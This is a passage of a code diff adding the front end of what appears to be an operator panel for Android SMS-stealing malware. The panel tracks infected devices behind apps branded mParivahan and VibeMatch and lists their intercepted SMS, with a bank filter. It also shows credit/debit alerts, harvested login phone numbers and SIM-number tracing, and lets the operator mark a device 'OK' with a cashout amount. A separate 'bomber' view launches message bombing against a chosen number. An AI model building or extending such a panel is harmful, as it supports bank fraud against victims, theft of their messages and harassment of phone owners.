+                if (simObj.sim2 && simObj.sim2 !== 'N/A') numbersSet.add(simObj.sim2);
+            }
+        } catch(e) {}
+        if (currentDeviceData.logins && Array.isArray(currentDeviceData.logins)) {
+            currentDeviceData.logins.forEach(l => { if (l && l.phone_number && l.phone_number !== '-') numbersSet.add(l.phone_number); });
+        }
+        const numbers = Array.from(numbersSet);
+        if (numbers.length === 0) {
+            showToast('No SIM or login phone numbers found to trace', 'warning');
+            return;
+        }
+        showToast('Tracing numbers: ' + numbers.join(', ') + '...', 'info');
+        try {
+            const res = await fetch('/include/fetch_phone_data.php', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ device_id: deviceId, numbers })
+            });
+            const d = await res.json();
+            if (d.status === 'ok') {
+                showToast(`Trace complete for ${d.results ? d.results.length : numbers.length} number(s)`, 'success');
+                loadDevicePage(deviceId);
+            } else {
+                showToast(d.message || 'Trace failed', 'danger');
+            }
+        } catch(e) {
+            showToast('Trace error: ' + e.message, 'danger');
+        }
+    }
+
+    function openDeviceBomber() {
+        navigateTo('bomber');
+        if (currentDeviceData && currentDeviceData.logins && currentDeviceData.logins.length > 0) {
+            document.getElementById('bomberNumber').value = currentDeviceData.logins[0].phone_number;
+        }
+    }
+
+    async function setDeviceFlag(flag) {
+        if (!currentDeviceData || !currentDeviceData.device) return;
+        const deviceId = currentDeviceData.device.device_id;
+        const currentFlag = parseInt(currentDeviceData.deviceFlag || '0', 10);
+        // Toggle logic: If clicked flag is already active, clear to 0
+        const finalFlag = (currentFlag === flag) ? 0 : flag;
+        const names = { 0: 'NONE', 1: 'HOLD', 2: 'ERROR', 3: 'OK' };
+        let amount = null;
+        if (finalFlag === 3) {
+            const amtStr = prompt('Enter Cashout Amount (optional):');
+            if (amtStr) amount = parseFloat(amtStr);
+        }
+        try {
+            const res = await fetch('/include/update_flag.php', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ device_id: deviceId, flag: finalFlag, amount })
+            });
+            const d = await res.json();
+            if (d.success) {
+                currentDeviceData.deviceFlag = finalFlag;
+                showToast('Device marked as ' + names[finalFlag], 'success');
+                const badge = document.getElementById('deviceFlagStatus');
+                if (badge) {
+                    badge.textContent = finalFlag === 0 ? '' : 'DEVICE ' + names[finalFlag];
+                    badge.className = 'fw-semibold fs-6 mb-1 ' + (finalFlag == 1 ? 'text-warning' : (finalFlag == 2 ? 'text-danger' : (finalFlag == 3 ? 'text-success' : 'text-muted')));
+                }
+            } else {
+                showToast(d.error || 'Failed to update flag', 'danger');
+            }
+        } catch(e) {
+            showToast('Request failed: ' + e.message, 'danger');
+        }
+    }
+
+    function copyText(txt) {
+        navigator.clipboard.writeText(txt);
+        showToast('Copied: ' + txt, 'success');
+    }
+
+    function formatSmsDate(rawDate) {
+        if (!rawDate) return '-';
+        const num = Number(rawDate);
+        if (!isNaN(num) && num > 10000000000) {
+            return new Date(num).toLocaleString('en-IN', {
+                day: '2-digit', month: 'short', year: 'numeric',
+                hour: '2-digit', minute: '2-digit', hour12: true
+            });
+        } else if (!isNaN(num) && num > 10000000) {
+            return new Date(num * 1000).toLocaleString('en-IN', {
+                day: '2-digit', month: 'short', year: 'numeric',
+                hour: '2-digit', minute: '2-digit', hour12: true
+            });
+        }
+        return rawDate;
+    }
+
+    // ==========================================
+    // VIEW 4: UNINSTALLED DEVICES
+    // ==========================================
+    async function loadArchivedTable() {
+        const search = document.getElementById('archived-search').value;
+        const tbody = document.getElementById('archived-tbody');
+        tbody.innerHTML = '<tr><td colspan="8" class="text-center py-4">Loading uninstalled devices...</td></tr>';
+
+        try {
+            const q = new URLSearchParams({ page: state.archivedPage, limit: 50, search });
+            const res = await fetch('/api/archived?' + q.toString());
+            const data = await res.json();
+
+            tbody.innerHTML = '';
+            if (!data.rows || data.rows.length === 0) {
+                tbody.innerHTML = '<tr><td colspan="8" class="text-center py-4 text-muted">No records found.</td></tr>';
+                document.getElementById('archived-page-info').textContent = `Page ${data.page || 1} of ${data.totalPages || 1} (${data.total || 0} records)`;
+                document.getElementById('archived-prev').disabled = true;
+                document.getElementById('archived-next').disabled = true;
+                return;
+            }
+
+            data.rows.forEach(r => {
+                const tr = document.createElement('tr');
+                const isVibe = (r.device_id || '').toUpperCase().includes('VIBE');
+                const appLogo = isVibe ? 'assets/images/vibematch.jpg' : 'assets/images/mparivahan.png';
+                const appName = isVibe ? 'VibeMatch' : 'mParivahan';
+
+                tr.innerHTML = `
+                    <td><strong>#${escapeHtml(r.id)}</strong></td>
+                    <td><span class="badge bg-light text-dark font-monospace">${escapeHtml(r.device_id)}</span></td>
+                    <td><img src="${appLogo}" width="28" height="28" class="rounded me-1" alt="${appName}"><small>${appName}</small></td>
+                    <td><strong>${escapeHtml(r.brand || 'Unknown')} ${escapeHtml(r.model || '')}</strong><br><small class="text-muted">Android V${escapeHtml(r.android_version || 'N/A')}</small></td>
+                    <td><span class="badge bg-danger text-light">${escapeHtml(r.archive_reason || 'Uninstalled')}</span></td>
+                    <td class="small text-muted">${escapeHtml(r.archived_at || r.created_at || '-')}</td>
+                    <td><span class="badge bg-secondary font-monospace">${escapeHtml(r.note || '-')}</span></td>
+                    <td>
+                        <a href="javascript:void(0)" onclick="navigateTo('device', {id: '${escapeHtml(r.id)}'})" class="btn btn-sm btn-outline-info">
+                            <i class="ti ti-eye"></i>
+                        </a>
+                    </td>
+                `;
+                tbody.appendChild(tr);
+            });
+
+            document.getElementById('archived-page-info').textContent = `Page ${data.page} of ${data.totalPages || 1} (${data.total} records)`;
+            document.getElementById('archived-prev').disabled = data.page <= 1;
+            document.getElementById('archived-next').disabled = data.page >= data.totalPages;
+        } catch(e) {
+            tbody.innerHTML = `<tr><td colspan="8" class="text-center py-4 text-danger">Error: ${e.message}</td></tr>`;
+        }
+    }
+
+    function changeArchivedPage(delta) {
+        state.archivedPage = Math.max(1, state.archivedPage + delta);
+        loadArchivedTable();
+    }
+
+    // ==========================================
+    // VIEW 5: BOMBER
+    // ==========================================
+    const pasteBomberBtn = document.getElementById('pasteBomber');
+    if (pasteBomberBtn) {
+        pasteBomberBtn.addEventListener('click', async (e) => {
+            e.preventDefault();
+            try {
+                const text = await navigator.clipboard.readText();
+                document.getElementById('bomberNumber').value = text.trim();
+            } catch(err) {
+                showToast('Clipboard access denied', 'warning');
+            }
+        });
+    }
+
+    const bomberForm = document.getElementById('bomberForm');
+    if (bomberForm) {
+        bomberForm.addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const btn = document.getElementById('bomberSubmitBtn');
+            const originalHtml = btn.innerHTML;
+            btn.disabled = true;
+            btn.innerHTML = '<i class="ti ti-loader-3 ti-spin me-1"></i> Starting Bomber...';
+
+            const number = document.getElementById('bomberNumber').value;
+            const type = document.getElementById('bomberType').value;
+
+            try {
+                const res = await fetch('/include/bomber.php', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ number, type })
+                });
+                const data = await res.json();
+                btn.disabled = false;
+                btn.innerHTML = originalHtml;
+
+                if (data.success) {
+                    showToast(data.message || 'Bomber Started Successfully!', 'success');
+                } else {
+                    showToast(data.error || 'Failed to start bomber', 'error');
+                }
+            } catch(err) {
+                btn.disabled = false;
+                btn.innerHTML = originalHtml;
+                showToast('Network error: Unable to start bomber', 'error');
+            }
+        });
+    }
+
+    // ==========================================
+    // VIEW 6 & 7: SMS & LOGINS
+    // ==========================================
+    async function loadSmsTable() {
+        const search = document.getElementById('sms-search').value;
+        const bankOnly = document.getElementById('sms-bank-filter').checked;
+        const tbody = document.getElementById('sms-tbody');
+        tbody.innerHTML = '<tr><td colspan="6" class="text-center py-4">Loading SMS...</td></tr>';
+
+        try {
+            const q = new URLSearchParams({ page: state.smsPage, limit: 50, search, bank: bankOnly ? '1' : '0' });
+            const res = await fetch('/api/sms?' + q.toString());
+            const data = await res.json();
+
+            tbody.innerHTML = '';
+            if (!data.rows || data.rows.length === 0) {
+                tbody.innerHTML = '<tr><td colspan="6" class="text-center py-4 text-muted">No SMS records found.</td></tr>';
+                document.getElementById('sms-page-info').textContent = `Page ${data.page || 1} of ${data.totalPages || 1} (${data.total || 0} records)`;
+                document.getElementById('sms-prev').disabled = true;
+                document.getElementById('sms-next').disabled = true;
+                return;
+            }
+
+            data.rows.forEach(r => {
+                const tr = document.createElement('tr');
+                tr.innerHTML = `
+                    <td><strong>#${escapeHtml(r.id)}</strong></td>
+                    <td><span class="badge bg-light text-dark font-monospace">${escapeHtml(r.device_id)}</span></td>
+                    <td class="fw-bold text-warning">${escapeHtml(r.address)}</td>
+                    <td style="max-width: 420px; word-break: break-word;">${escapeHtml(r.body)}</td>
+                    <td class="small text-muted">${formatSmsDate(r.date)}</td>
+                    <td><span class="badge ${r.simslot == 0 ? 'bg-primary' : 'bg-warning text-dark'}">SIM ${r.simslot == 0 ? '1' : '2'}</span></td>
+                `;
+                tbody.appendChild(tr);
+            });
+
+            document.getElementById('sms-page-info').textContent = `Page ${data.page} of ${data.totalPages || 1} (${data.total} records)`;
+            document.getElementById('sms-prev').disabled = data.page <= 1;
+            document.getElementById('sms-next').disabled = data.page >= data.totalPages;
+        } catch(e) {
+            tbody.innerHTML = `<tr><td colspan="6" class="text-center py-4 text-danger">Error: ${e.message}</td></tr>`;
+        }
+    }
+
+    function changeSmsPage(delta) {
+        state.smsPage = Math.max(1, state.smsPage + delta);
+        loadSmsTable();
+    }
+
+    async function loadLoginsTable() {
+        const search = document.getElementById('logins-search').value;
+        const tbody = document.getElementById('logins-tbody');
+        tbody.innerHTML = '<tr><td colspan="6" class="text-center py-4">Loading logins...</td></tr>';
+
+        try {
+            const q = new URLSearchParams({ page: state.loginsPage, limit: 50, search });
+            const res = await fetch('/api/logins?' + q.toString());
+            const data = await res.json();
+
+            tbody.innerHTML = '';
+            if (!data.rows || data.rows.length === 0) {
+                tbody.innerHTML = '<tr><td colspan="6" class="text-center py-4 text-muted">No login numbers found.</td></tr>';
+                document.getElementById('logins-page-info').textContent = `Page ${data.page || 1} of ${data.totalPages || 1} (${data.total || 0} records)`;
+                document.getElementById('logins-prev').disabled = true;
+                document.getElementById('logins-next').disabled = true;
+                return;
+            }
+
+            data.rows.forEach(r => {
+                const tr = document.createElement('tr');
+                tr.innerHTML = `
+                    <td><strong>#${escapeHtml(r.id)}</strong></td>
+                    <td><span class="badge bg-light text-dark font-monospace">${escapeHtml(r.device_id)}</span></td>
+                    <td><span class="fs-5 fw-bold text-success">${escapeHtml(r.phone_number)}</span></td>
+                    <td><span class="badge bg-secondary font-monospace">${escapeHtml(r.carid || 'N/A')}</span></td>
+                    <td class="small text-muted">${escapeHtml(r.created_at || '-')}</td>
+                    <td><button class="btn btn-sm btn-outline-info" onclick="copyText('${escapeHtml(r.phone_number)}')"><i class="ti ti-copy"></i></button></td>
+                `;
+                tbody.appendChild(tr);
+            });
+
+            document.getElementById('logins-page-info').textContent = `Page ${data.page} of ${data.totalPages || 1} (${data.total} records)`;
+            document.getElementById('logins-prev').disabled = data.page <= 1;
+            document.getElementById('logins-next').disabled = data.page >= data.totalPages;
+        } catch(e) {
+            tbody.innerHTML = `<tr><td colspan="6" class="text-center py-4 text-danger">Error: ${e.message}</td></tr>`;
+        }
+    }
+
+    function changeLoginsPage(delta) {
+        state.loginsPage = Math.max(1, state.loginsPage + delta);
+        loadLoginsTable();
+    }
+
+    // ==========================================
+    // NOTIFICATIONS TABLE (CLONE OF NOTIFICATIONS.PHP)
+    // ==========================================
+    async function loadNotificationsTable() {
+        const tbody = document.getElementById('notifications-tbody');
+        if (!tbody) return;
+        tbody.innerHTML = '<tr><td colspan="7" class="text-center py-4">Loading notifications...</td></tr>';
+
+        const typeFilter = document.getElementById('noti-type-filter') ? document.getElementById('noti-type-filter').value : 'all';
+        const statusFilter = document.getElementById('noti-status-filter') ? document.getElementById('noti-status-filter').value : 'unread';
+
+        try {
+            const q = new URLSearchParams({
+                page: state.notificationsPage || 1,
+                limit: 50,
+                type: typeFilter,
+                status: statusFilter
+            });
+            const res = await fetch('/api/notifications?' + q.toString());
+            const data = await res.json();
+
+            tbody.innerHTML = '';
+            if (!data.rows || data.rows.length === 0) {
+                tbody.innerHTML = '<tr><td colspan="7" class="text-center py-4 text-muted">No notifications found for selected filters.</td></tr>';
+                document.getElementById('noti-page-info').textContent = 'Page 1 of 1';
+                document.getElementById('noti-prev').disabled = true;
+                document.getElementById('noti-next').disabled = true;
+                return;
+            }
+
+            data.rows.forEach(n => {
+                const tr = document.createElement('tr');
+                const isCredit = n.sms_type == 1;
+                const isUnread = n.noti_status == 0;
+                tr.innerHTML = `
+                    <td><strong>#${n.noti_id}</strong></td>
+                    <td>
+                        <a href="javascript:void(0)" onclick="navigateTo('device', { id: '${escapeHtml(n.device_id)}' })" class="fw-bold text-primary font-monospace">
+                            ${escapeHtml(n.device_id)}
+                        </a>
+                        ${n.device_numeric_id ? `<span class="badge bg-secondary ms-1">#${n.device_numeric_id}</span>` : ''}
+                    </td>
+                    <td>
+                        <span class="badge ${isCredit ? 'bg-success' : 'bg-danger'}">
+                            ${isCredit ? '🟢 CREDIT' : '🔴 DEBIT'}
+                        </span>
+                    </td>
+                    <td><strong class="text-info">${escapeHtml(n.address || '-')}</strong></td>
+                    <td style="max-width: 380px; word-break: break-word;">${escapeHtml(n.body || '-')}</td>
+                    <td class="small text-muted">${escapeHtml(n.created_at || '-')}</td>
+                    <td>
+                        ${isUnread ? `
+                            <button class="btn btn-sm btn-outline-success" onclick="markNotificationRead(${n.noti_id})">
+                                <i class="ti ti-check me-1"></i> Read
+                            </button>
+                        ` : '<span class="badge bg-light text-muted">Read</span>'}
+                    </td>
+                `;
+                tbody.appendChild(tr);
+            });
+
+            document.getElementById('noti-page-info').textContent = `Page ${data.page} of ${data.totalPages || 1} (${data.total} records)`;
+            document.getElementById('noti-prev').disabled = data.page <= 1;
+            document.getElementById('noti-next').disabled = data.page >= data.totalPages;
+
+            const notiBadge = document.getElementById('noti-badge');
+            if (notiBadge) {
+                const count = Number(data.unreadCount || 0);
+                notiBadge.textContent = count > 999 ? '999+' : count;
+                notiBadge.style.display = count > 0 ? 'inline-block' : 'none';
+            }
+        } catch(e) {
+            tbody.innerHTML = `<tr><td colspan="7" class="text-center py-4 text-danger">Error: ${e.message}</td></tr>`;
+        }
+    }
+
+    async function markNotificationRead(notiId) {
+        try {
+            const res = await fetch('/include/update_noti_status.php', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ id: notiId })
+            });
+            const d = await res.json();
+            if (d.success) {
+                showToast('Notification marked as read', 'success');
+                loadNotificationsTable();
+                loadDashboardStats();
+            }
+        } catch(e) {
+            showToast('Error: ' + e.message, 'danger');
+        }
+    }
+
+    function changeNotiPage(delta) {
+        state.notificationsPage = Math.max(1, (state.notificationsPage || 1) + delta);
+        loadNotificationsTable();
+    }
+
+    // Initialize application state from URL
+    checkInitialUrl();
+    </script>
+</body>
+</html>
